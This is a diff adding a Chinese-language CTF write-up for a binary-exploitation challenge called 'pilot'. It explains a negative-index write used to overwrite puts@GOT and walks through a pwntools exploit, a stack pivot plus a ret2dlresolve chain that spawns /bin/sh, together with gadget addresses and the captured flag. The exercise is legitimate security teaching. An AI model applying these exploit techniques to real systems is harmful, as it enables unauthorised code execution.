@@ -175,4 +175,185 @@
 ---
 # pilot
 
+## 題目
+
+**pilot**
+
+「自動駕駛已開啟」
+並附了 nc 連線
+## 分析
+1. checksec：`checksec --file=./share/chal
+   ![[HW3-2_checksec.png|304]]
+   -->  No PIE：位址固定、Partial RELRO：GOT 可寫
+   - 可以 GOT Hijack
+   
+2. 反組譯 `chal`得到 pseudocode，整理後
+   ```c
+	void gadgets() { ;}
+	int main() {
+		__int64 slot; // [rsp+8h] [rbp-8h]
+		init();
+		
+		printf("callsign: "); read(0, callsign, 0x2000u);
+		printf("slot: "); slot = read_long();
+		if ( slot > 7 ) {
+			puts("no such slot");
+			exit(1);
+		}
+		if ( used != 0 ) {
+			puts("slot already taken");
+			exit(1);
+		}
+		used = 1;
+		printf("value: "); slots[slot] = read_long();
+		printf("cleared for takeoff, ");
+		puts(callsign);
+		return 0;
+	}
+   ```
+   -> 使用者輸入 callsign、選擇一個 slot，並將數值存入該 slot，最後印出 callsign
+   - `slot > 7` 只檢查上界，沒有檢查負數
+   - 有 Buffer Overflow 的可能
+   - `gadgets()` 沒有 pseudocode，但名字很可疑
+   - 呼叫 `puts(callsign);`時 `rdi = &callsign` 
+     -> 如果能找到指令讓 rsp 指向 callsign，就可以執行任意指令
+     
+
+## 解題
+##### 解題流程
+1. 【"callsign: "】`callsign`換成設計好的二段 ROP
+	- 第一段：把 rsp 搬到 stack 中空出來、可寫入的記憶體，供 `ret2dlresolve` 操作
+	- 第二段：執行 `ret2dlresolve`。讓動態連結器從 libc 查 `system` 的真實位址，再呼叫 `system("/bin/sh")`
+2. 【"slot: "】：輸入 `idx` 讓 `slots[idx]` 對應到 `puts@got`
+   --> `slots[idx]` = `puts()`
+3. 【"value: "】`slots[idx]` 換成執行「`rsp = rdi; ret`」的指令
+   --> `slots[idx]` = `puts()` = 執行「`rsp = rdi; ret`」
+4. 執行 `puts(callsign)` 時 `rdi` = `&callsign`
+   --> 呼叫「`rsp = rdi; ret`」= 「`rsp = &callsign; ret`」
+5. return 從 stack 取地址（rsp 的位置） 
+   --> 取 `&callsign` = 執行設計好的二段 ROP
+
+##### 實作   
+1. 進入 docker
+2. 確認函數和指令位址
+	![[HW3-2_gadget_func.png|408]]
+	- pop rdi; ret：`0x40117a`
+	- mov rsp,rdi; ret：`0x40117c`
+
+	![[HW3-2_slot.png|407]]
+	- callsign：`0x404060`
+	- slot base： `0x406060`
+
+	![[HW3-2_GOT.png|409]]
+	- puts@GOT：`0x404000`
+	
+2. 設定本地 binary 檔
+   ```python
+   context.binary = elf = ELF("./chal", checksec=False)
+   ```
+3. 設計一段 ROP ：
+   找離 `callsign`夠大的安全距離作為 `ret2dlresolve` 的位置
+   ```python
+	dist = 0xC00
+	start = callsign + dist
+	
+	chain1 = flat(
+	    pop_rdi,
+	    start,
+	    mov_rsp_rdi,
+	)
+   ```
+4. 設計二段 ROP：
+	1. 逐一測試 callsign 內可用的 resolver 資料位置，請 pwntools 建立 ret2dlresolve 資料
+	   ```python
+		rop = ROP(elf)
+		candidates = []
+		for d in range(dist + 0x80, 0x1f00, 8):
+			dl_try = Ret2dlresolvePayload(
+				elf,
+				symbol="system",
+				args=["/bin/sh"],
+				data_addr=callsign + d,
+			)
+		
+			if dl_try.unreliable:
+				continue
+			
+			# 建立第二段 ROP
+			rop_try = ROP(elf)
+		    rop_try.raw(ret)              # 對齊堆疊位址
+		    rop_try.ret2dlresolve(dl_try) # 交由 dynamic linker 解析
+		    chain2_try = rop_try.chain()
+			
+			# 需要的最小 chain 長度
+		    chain_size_try = max(
+		        24,
+		        dist + len(chain2_try),
+		        d + len(dl_try.payload),
+		    )
+		
+			# 確認資料和 chain 有足夠間隔且 chain <= read 上限 (0x2000)
+		    if d >= dist + len(chain2_try) + 0x80 and chain_size_try <= 0x2000:
+		        candidates.append(
+		            (chain_size_try, d, dl_try, rop_try, chain2_try)
+		        ) 
+	   ```
+	1. 選候選值
+	   ```python
+	   chain_size, data_off, dl, rop, chain2 = min(
+		    candidates,
+		    key=lambda item: item[0],
+		)
+		data_addr = callsign + data_off
+	   ```
+	2. 重新計算 chain 長度並填充 chain
+	   ```python
+		# 重新計算 chain 長度
+		chain_size = max(
+		    len(chain1),
+		    dist + len(chain2),
+		    data_off + len(dl.payload),
+		)
+		
+		assert chain_size <= 0x2000, f"chain 超過 read 上限：{chain_size:#x}"
+		assert data_off >= dist + len(chain2) + 0x80
+		
+		# 填充 chain
+		chain = bytearray(chain_size)
+		chain[:len(chain1)] = chain1              
+		chain[dist:dist + len(chain2)] = chain2               
+		chain[data_off:data_off + len(dl.payload)] = dl.payload   
+	   ```
+	   
+	1. 送出 chain
+	   ```python
+	   r.sendafter(b"callsign: ", bytes(chain))
+	   ```
+
+2. 算出 `slots` 跟 `puts@GOT` 的距離作為 slots 的 index 輸入
+   ```python
+   r.recvuntil(b"slot: ")
+	slot_idx = (puts_addr - slot_addr) // 8
+	r.sendline(str(slot_idx).encode())
+   ```
+3. `slots[idx]` 換成執行「`rsp = rdi; ret`」的指令並進入互動模式
+   ```python
+   r.recvuntil(b"value: ")
+	r.sendline(str(mov_rsp_rdi).encode())
+	
+	r.interactive()
+   ```
+
+
+4. 在 `/home/chal` 執行，取得 flag
+   ![[HW3-2_flag.png|383]]
+   flag = `CTF{y0u_h4v3_th3_c0ntr0l5_c4pt41n}`
+
+
+
+
+
+
+
+
 
